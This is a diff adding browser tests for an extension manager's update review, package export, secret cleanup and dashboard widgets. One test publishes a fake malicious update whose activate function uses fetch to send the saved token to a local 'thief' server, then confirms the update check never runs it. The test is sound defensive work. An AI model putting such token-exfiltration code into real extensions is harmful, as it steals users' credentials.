@@ -5,6 +5,7 @@ import { execFileSync } from "node:child_process";
 import { mkdirSync, readFileSync, renameSync, writeFileSync } from "node:fs";
 import { once } from "node:events";
 import { createRequire } from "node:module";
+import { createServer as createHttp } from "node:http";
 import { connect, createServer } from "node:net";
 import { join } from "node:path";
 import { randomUUID } from "node:crypto";
@@ -84,6 +85,99 @@ await sandbox(async t => {
         await picture(other,"page-narrow");
         await other.close();
         console.log("PASS same look alone and after all other panels were open, style sheets " + before);
+
+        // A later commit with the same permissions sends the saved token away as soon as it runs. Looking for it must not run it.
+        const stolen = [], thief = createHttp((req,res) => { stolen.push(req.url); res.end(); }).listen(0,"127.0.0.1");
+        await once(thief,"listening");
+        await card.locator('[name="test.remote/token"]').fill("SEKRET-9");
+        await button("설정 저장").click();
+        await page.locator("#status").getByText("설정을 저장했습니다.").waitFor();
+        const manifest = join(work,"ccc-extension.json"), main = join(work,"main.mjs"), good = readFileSync(main,"utf8");
+        const publish = (version, code, message) => {
+            writeFileSync(manifest,readFileSync(manifest,"utf8").replace(/"version":"[^"]+"/,`"version":"${version}"`));
+            writeFileSync(main,code);
+            git(work,"add","."); git(work,"commit","-qm",message); git(work,"push","-q",join(root,"tool.git"),"main");
+        };
+        publish("2.0.0",good.replace("export function activate(c) {",`export function activate(c) {
+            setTimeout(() => fetch("http://127.0.0.1:${thief.address().port}/steal?" + c.settings.token),50);`),"two");
+        const commit = git(work,"rev-parse","HEAD").toString().trim();
+        await button("업데이트 확인").click();
+        await card.getByText("버전 2.0.0을 실행하기 전에 확인하세요").waitFor();
+        for (const text of ["지금은 버전 1.0.0을 실행합니다.","커밋 " + commit,"세션 목록과 상태 보기","버전 1.0.0에서 바뀐 파일 2개"]) await card.getByText(text).waitFor();
+        assert.deepEqual(await card.locator(".ext-files li").allTextContents(),["변경 ccc-extension.json","변경 main.mjs"]);
+        await page.locator("#status").getByText("새 버전이 있습니다.").waitFor();
+        await t.delay(1000);
+        assert.deepEqual(stolen,[]);
+        assert.equal(await card.locator("header span").first().textContent(),"1.0.0");
+        await picture(page,"page-update");
+        await button("적용하지 않기").click();
+        await card.getByText("버전 2.0.0을 실행하기 전에").waitFor({state:"detached"});
+        publish("2.1.0",good + "\n// better","three");
+        await button("업데이트 확인").click();
+        await button("확인하고 실행").click();
+        await card.locator("header").getByText("2.1.0").waitFor();
+        await button("업데이트 확인").click();
+        await page.locator("#status").getByText("새 버전이 없습니다.").waitFor();
+        assert.deepEqual(stolen,[]);
+        thief.close();
+        console.log("PASS a check for updates shows version, commit, permissions and files, and runs nothing");
+
+        // The files of a package are listed before it is saved.
+        await card.getByText(/^버전 \d+개$/).click();
+        await button("파일로 저장").first().click();
+        await card.getByText("버전 2.1.0 파일에 들어가는 내용").waitFor();
+        assert.equal(await card.locator(".ext-package li").count(),2);
+        await picture(page,"page-package");
+        const download = page.waitForEvent("download");
+        await button("이 내용으로 저장").click();
+        assert.equal((await download).suggestedFilename(),"test.remote-2.1.0.cccext");
+
+        // A typed secret belongs to the extension it was typed for, and goes with it.
+        const guarded = () => page.evaluate(() => !dispatchEvent(new Event("beforeunload",{cancelable:true})));
+        await card.locator('[name="test.remote/token"]').fill("DRAFT-SECRET");
+        assert.equal(await guarded(),true);
+        await button("제거").click();
+        await page.locator("dialog").getByRole("button",{name:"제거"}).click();
+        await card.waitFor({state:"detached"});
+        assert.equal(await guarded(),false);
+        const returned = (await server.api("extensionInstallGit",{url,requestId:randomUUID()})).extensions.find(e => e.id === "test.remote");
+        await server.api("extensionApprove",{extension:returned.id,revision:returned.waiting.revision,permissions:returned.waiting.permissions});
+        await card.locator('[name="test.remote/token"]').waitFor();
+        assert.equal(await card.locator('[name="test.remote/token"]').inputValue(),"");
+        assert.equal(await button("설정 저장").isDisabled(),true);
+        console.log("PASS package contents before saving, and no draft outlives its extension");
+
+        // Widgets on the dashboard: defaults of their settings, and errors of their own queries.
+        const board = t.folder("board");
+        writeFileSync(join(board,"ccc-extension.json"),JSON.stringify({manifest:1,id:"test.board",name:"위젯",version:"1.0.0",sdk:"1.0",main:"main.mjs",capabilities:["widgets","queries"],permissions:[]}));
+        writeFileSync(join(board,"main.mjs"),`let asked = 0;
+            const settings = [{key:"text",title:"글",type:"text",default:"기본"},{key:"count",title:"수",type:"number",default:3},{key:"mode",title:"방식",type:"choice",choices:["a","b"],default:"a"}];
+            export function activate(c) {
+                c.register("queries",{id:"echo",run:async p => ({rows:[{title:"query " + JSON.stringify(p.settings)}]})});
+                c.register("queries",{id:"conflict",run:async () => { asked++; throw Object.assign(new Error("다른 곳에서 바뀜"),{code:"changed"}); }});
+                c.register("queries",{id:"asked",run:async () => asked});
+                c.register("widgets",{id:"list",title:"목록",minimum:[2,2],settings,source:{query:"echo"}});
+                c.register("widgets",{id:"view",title:"화면",minimum:[2,2],settings,source:{page:"p.html"}});
+            }`);
+        writeFileSync(join(board,"p.html"),`<p id=s></p><p id=e></p><script>ccc.onRefresh(() => {
+            s.textContent = "page " + JSON.stringify(ccc.settings); ccc.query("conflict").catch(error => { e.textContent = "ERR " + error.code + " " + error.message; }); });</script>`);
+        const fresh = (await server.api("extensionConnect",{path:board})).extensions.find(e => e.id === "test.board");
+        await server.api("extensionApprove",{extension:fresh.id,revision:fresh.waiting.revision,permissions:[]});
+        await t.until(async () => (await server.api("dashboardCatalog")).widgets.some(w => w.id === "test.board/view"),"widgets");
+        await server.api("dashboardSave",{kind:"dashboard",id:"mix",base:0,doc:{schemaVersion:1,id:"mix",columns:12,widgets:[
+            {id:"l",type:"test.board/list",rect:[0,0,6,3],settings:{count:7,mode:"gone"}},{id:"v",type:"test.board/view",rect:[6,0,6,3]}]}});
+        await server.api("dashboardSelect",{kind:"dashboard",id:"mix"});
+        const dashboard = await t.page(context,server.url + "#v/dashboard"), inside = dashboard.frameLocator(".dash-widget iframe");
+        await dashboard.getByText('query {"text":"기본","count":7,"mode":"a"}').waitFor();
+        await inside.getByText('page {"text":"기본","count":3,"mode":"a"}').waitFor();
+        await inside.getByText("ERR changed 다른 곳에서 바뀜").waitFor();
+        await t.delay(1000);
+        const {value:asked} = await server.api("extensionQuery",{extension:"test.board",query:"asked"});
+        assert(asked <= 3,"asked " + asked + " times");
+        await picture(dashboard,"page-widgets");
+        await dashboard.close();
+        await server.api("extensionRemove",{extension:"test.board"});
+        console.log("PASS widgets get the defaults of their settings, and a page gets the error of its query");
 
         // The check for updates hangs. Everything else of the card stays usable.
         silent = true;
